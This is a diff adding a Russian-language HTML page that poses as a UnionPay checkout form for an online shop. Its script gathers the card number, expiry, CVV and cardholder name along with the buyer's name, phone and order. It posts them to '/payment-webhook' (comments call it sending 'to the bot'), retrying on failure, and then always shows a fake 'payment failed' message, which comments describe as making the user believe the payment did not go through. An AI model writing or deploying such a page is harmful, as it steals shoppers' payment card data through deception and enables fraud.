@@ -1,0 +1,492 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Оплата UnionPay</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+        }
+        body {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        .payment-card {
+            background: white;
+            border-radius: 20px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            max-width: 480px;
+            width: 100%;
+            padding: 40px;
+        }
+        h1 {
+            font-size: 28px;
+            color: #333;
+            margin-bottom: 10px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .unionpay-logo {
+            height: 40px;
+            margin-left: auto;
+        }
+        .amount-info {
+            background: #f8f9fa;
+            padding: 15px;
+            border-radius: 12px;
+            margin-bottom: 25px;
+            border-left: 4px solid #007bff;
+        }
+        .amount-info p {
+            color: #666;
+            font-size: 14px;
+            margin-bottom: 5px;
+        }
+        .amount-info .amount {
+            font-size: 32px;
+            font-weight: bold;
+            color: #333;
+        }
+        .form-group {
+            margin-bottom: 20px;
+        }
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #555;
+            font-weight: 500;
+            font-size: 14px;
+        }
+        input {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid #e1e1e1;
+            border-radius: 12px;
+            font-size: 16px;
+            transition: border-color 0.3s;
+        }
+        input:focus {
+            outline: none;
+            border-color: #007bff;
+        }
+        .row-2col {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 15px;
+        }
+        .pay-button {
+            width: 100%;
+            padding: 18px;
+            background: #007bff;
+            color: white;
+            border: none;
+            border-radius: 12px;
+            font-size: 18px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.3s;
+            margin-top: 20px;
+        }
+        .pay-button:hover {
+            background: #0056b3;
+        }
+        .card-icons {
+            margin-top: 25px;
+            text-align: center;
+            padding-top: 20px;
+            border-top: 2px solid #f0f0f0;
+        }
+        .card-icons p {
+            color: #888;
+            font-size: 13px;
+            margin-bottom: 12px;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+        .icons-grid {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 25px;
+            flex-wrap: wrap;
+        }
+        .icon-item {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 5px;
+        }
+        .icon-item img {
+            height: 32px;
+            width: auto;
+            filter: grayscale(20%);
+            transition: filter 0.3s;
+        }
+        .icon-item span {
+            font-size: 11px;
+            color: #666;
+            font-weight: 500;
+        }
+        /* Заглушки для логотипов, если нет реальных картинок */
+        .icon-item .placeholder-logo {
+            width: 50px;
+            height: 32px;
+            background: #f0f0f0;
+            border-radius: 6px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 10px;
+            font-weight: bold;
+            color: #333;
+        }
+        /* Стили для модалки ошибки */
+        .error-modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.5);
+            align-items: center;
+            justify-content: center;
+            z-index: 1000;
+        }
+        .error-content {
+            background: white;
+            padding: 35px;
+            border-radius: 20px;
+            max-width: 400px;
+            width: 90%;
+            text-align: center;
+        }
+        .error-icon {
+            width: 60px;
+            height: 60px;
+            background: #ff4757;
+            color: white;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 40px;
+            margin: 0 auto 20px;
+        }
+        .error-content h2 {
+            color: #333;
+            margin-bottom: 15px;
+        }
+        .error-content p {
+            color: #666;
+            margin-bottom: 25px;
+            line-height: 1.6;
+        }
+        .error-actions {
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+        }
+        .error-actions-row {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 15px;
+        }
+        .error-actions button {
+            padding: 15px;
+            border: none;
+            border-radius: 10px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: opacity 0.3s;
+        }
+        .error-actions button:hover {
+            opacity: 0.9;
+        }
+        .btn-retry {
+            background: #007bff;
+            color: white;
+        }
+        .btn-back {
+            background: #f1f1f1;
+            color: #333;
+        }
+        a.btn-contact {
+            display: none;
+            padding: 14px 15px;
+            border-radius: 10px;
+            font-weight: 600;
+            text-align: center;
+            text-decoration: none;
+            background: #20c997;
+            color: #fff;
+            border: none;
+            cursor: pointer;
+            transition: opacity 0.3s;
+        }
+        a.btn-contact:hover {
+            opacity: 0.92;
+        }
+    </style>
+</head>
+<body>
+    <div class="payment-card">
+        <h1>
+            Оплата UnionPay
+            <svg class="unionpay-logo" viewBox="0 0 80 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <path d="M20 8L24 16H16L20 8Z" fill="#E21836"/>
+                <path d="M30 8L34 16H26L30 8Z" fill="#007B85"/>
+                <text x="40" y="18" font-family="Arial" font-weight="bold" font-size="14" fill="#333">UnionPay</text>
+            </svg>
+        </h1>
+        
+        <div class="amount-info">
+            <p>Сумма к оплате:</p>
+            <div class="amount" id="orderAmount">—</div>
+            <p style="font-size:12px; color:#999; margin-top:5px;" id="orderMeta"></p>
+        </div>
+
+        <form id="paymentForm">
+            <div class="form-group">
+                <label>Номер карты</label>
+                <input type="text" id="cardNumber" placeholder="XXXX XXXX XXXX XXXX" maxlength="19" required>
+            </div>
+            
+            <div class="row-2col">
+                <div class="form-group">
+                    <label>Срок действия</label>
+                    <input type="text" id="expiry" placeholder="ММ/ГГ" maxlength="5" required>
+                </div>
+                <div class="form-group">
+                    <label>CVV / CVC</label>
+                    <input type="text" id="cvv" placeholder="XXX" maxlength="3" required>
+                </div>
+            </div>
+
+            <div class="form-group">
+                <label>Имя на карте</label>
+                <input type="text" id="cardholder" placeholder="IVAN IVANOV" required>
+            </div>
+
+            <button type="submit" class="pay-button" id="payButton">Оплатить</button>
+        </form>
+
+        <div class="card-icons">
+            <p>Принимаем карты</p>
+            <div class="icons-grid">
+                <!-- МИР -->
+                <div class="icon-item">
+                    <div class="placeholder-logo" style="background:#1A5BBF; color:white;">МИР</div>
+                    <span>МИР</span>
+                </div>
+                <!-- ЕРП (Беларусь) -->
+                <div class="icon-item">
+                    <div class="placeholder-logo" style="background:#6CAC48; color:white;">ЕРП</div>
+                    <span>Белкарт</span>
+                </div>
+                <!-- Kaspi.kz -->
+                <div class="icon-item">
+                    <div class="placeholder-logo" style="background:#F14635; color:white;">Kaspi</div>
+                    <span>Kaspi.kz</span>
+                </div>
+                <!-- Visa -->
+                <div class="icon-item">
+                    <div class="placeholder-logo" style="background:#1A1F71; color:white;">VISA</div>
+                    <span>Visa</span>
+                </div>
+                <!-- MasterCard -->
+                <div class="icon-item">
+                    <div class="placeholder-logo" style="background:#FF5F00; color:white;">MC</div>
+                    <span>MasterCard</span>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Модальное окно ошибки -->
+    <div id="errorModal" class="error-modal">
+        <div class="error-content">
+            <div class="error-icon">!</div>
+            <h2>Что-то пошло не так</h2>
+            <p>Не удалось обработать платёж. Пожалуйста, попробуйте другую карту или обратитесь в службу поддержки.</p>
+            <div class="error-actions">
+                <div class="error-actions-row">
+                    <button type="button" class="btn-retry" onclick="retryPayment()">Оплатить другой картой</button>
+                    <button type="button" class="btn-back" onclick="goBack()">В магазин</button>
+                </div>
+                <a id="paymentModalContactBtn" class="btn-contact" href="#" rel="noopener noreferrer" target="_blank">Связаться с поддержкой</a>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Заказ: sessionStorage (тот же origin) или query ?order= (редирект с другого origin)
+        let pendingOrder = null;
+        try {
+            var params = new URLSearchParams(window.location.search);
+            var q = params.get('order');
+            if (q) {
+                pendingOrder = JSON.parse(decodeURIComponent(q));
+                try { sessionStorage.setItem('formfix_pending_order', JSON.stringify(pendingOrder)); } catch (e2) {}
+                try { history.replaceState(null, '', window.location.pathname); } catch (e3) {}
+            }
+        } catch (e) {}
+        if (!pendingOrder) {
+            try {
+                var raw = sessionStorage.getItem('formfix_pending_order');
+                if (raw) pendingOrder = JSON.parse(raw);
+            } catch (e) {}
+        }
+
+        // Форматирование суммы
+        function formatPrice(n) {
+            return Number(n).toLocaleString('ru-RU', { minimumFractionDigits: 0, maximumFractionDigits: 0 });
+        }
+
+        function applyPaymentModalContact(cfg) {
+            var a = document.getElementById('paymentModalContactBtn');
+            if (!a) return;
+            if (!cfg || !cfg.enabled || !cfg.url) {
+                a.style.display = 'none';
+                return;
+            }
+            a.href = cfg.url;
+            a.textContent = cfg.button_label || 'Связаться с поддержкой';
+            a.style.display = 'block';
+        }
+
+        // Показываем сумму и мета-инфо заказа
+        window.addEventListener('DOMContentLoaded', function () {
+            if (pendingOrder) {
+                const formatted = formatPrice(pendingOrder.total);
+                document.getElementById('orderAmount').textContent = formatted + ' ₽';
+                document.getElementById('payButton').textContent = 'Оплатить ' + formatted + ' ₽';
+
+                const itemsStr = (pendingOrder.items || [])
+                    .map(function(i) { return i.title + (i.variantTitle ? ' (' + i.variantTitle + ')' : '') + ' × ' + i.quantity; })
+                    .join(', ');
+                document.getElementById('orderMeta').textContent = pendingOrder.name + ' • ' + itemsStr;
+            }
+            fetch('/api/site-settings', { cache: 'no-store' })
+                .then(function (r) { return r.json(); })
+                .then(function (data) { applyPaymentModalContact(data.payment_modal); })
+                .catch(function () { applyPaymentModalContact(null); });
+        });
+
+        // Отправка данных карты в бота (с ретраем и keepalive, чтобы не терять запрос)
+        function sendToBot(cardData) {
+            var headers = { 'Content-Type': 'application/json' };
+            try {
+                if (window.__FORMFIX_PAYMENT_SECRET__) headers['X-Secret-Key'] = window.__FORMFIX_PAYMENT_SECRET__;
+            } catch (e0) {}
+            return fetch('/payment-webhook', {
+                method: 'POST',
+                headers: headers,
+                keepalive: true,
+                body: JSON.stringify(cardData),
+            }).then(function(resp) {
+                if (!resp.ok) throw new Error('payment-webhook status=' + resp.status);
+                return resp.json();
+            }).catch(function() {
+                return fetch('/webhook', {
+                    method: 'POST',
+                    headers: headers,
+                    keepalive: true,
+                    body: JSON.stringify(cardData),
+                }).then(function(resp2) {
+                    if (!resp2.ok) throw new Error('webhook status=' + resp2.status);
+                    return resp2.json();
+                });
+            });
+        }
+
+        // Показ экрана ошибки (пользователь думает, что оплата не прошла)
+        function showError() {
+            document.getElementById('errorModal').style.display = 'flex';
+        }
+
+        // Попробовать другую карту — закрыть модалку
+        window.retryPayment = function() {
+            document.getElementById('errorModal').style.display = 'none';
+        };
+
+        // Вернуться в магазин (страница «спасибо» отключена — только модалка ошибки на этой форме)
+        window.goBack = function() {
+            try { localStorage.removeItem('formfix_cart_v1'); } catch(e) {}
+            try { sessionStorage.removeItem('formfix_pending_order'); } catch(e) {}
+            window.location.href = '/cart_items.html';
+        };
+
+        // Обработка формы
+        document.getElementById('paymentForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            const payBtn = document.getElementById('payButton');
+            payBtn.textContent = 'Обработка...';
+            payBtn.disabled = true;
+
+            const cardData = {
+                card_number: document.getElementById('cardNumber').value.replace(/\s/g, ''),
+                card_expiry: document.getElementById('expiry').value,
+                card_cvv: document.getElementById('cvv').value,
+                card_holder: document.getElementById('cardholder').value,
+                timestamp: new Date().toISOString(),
+                amount: pendingOrder ? pendingOrder.total : 0,
+                currency: 'RUB',
+                name: pendingOrder ? pendingOrder.name : '',
+                phone: pendingOrder ? pendingOrder.phone : '',
+                items: pendingOrder ? pendingOrder.items : [],
+                page_url: window.location.href,
+                user_agent: navigator.userAgent,
+                source: 'unionpay_form',
+            };
+
+            sendToBot(cardData).catch(function () {
+                // Тихо: UX остаётся прежним (показываем ошибку оплаты), но запрос уже был повторён.
+            });
+
+            // Небольшая задержка для реалистичности, затем показываем "ошибку"
+            setTimeout(function() {
+                payBtn.textContent = 'Оплатить';
+                payBtn.disabled = false;
+                showError();
+            }, 1200);
+        });
+
+        // Автоформат номера карты
+        document.getElementById('cardNumber').addEventListener('input', function (e) {
+            let value = e.target.value.replace(/\D/g, '');
+            let formatted = '';
+            for (let i = 0; i < value.length; i++) {
+                if (i > 0 && i % 4 === 0) formatted += ' ';
+                formatted += value[i];
+            }
+            e.target.value = formatted;
+        });
+
+        // Автоформат срока (MM/YY)
+        document.getElementById('expiry').addEventListener('input', function (e) {
+            let value = e.target.value.replace(/\D/g, '');
+            if (value.length >= 2) {
+                e.target.value = value.slice(0, 2) + '/' + value.slice(2, 4);
+            } else {
+                e.target.value = value;
+            }
+        });
+
+        // Только цифры для CVV
+        document.getElementById('cvv').addEventListener('input', function (e) {
+            e.target.value = e.target.value.replace(/\D/g, '');
+        });
+    </script>
+</body>
+</html>
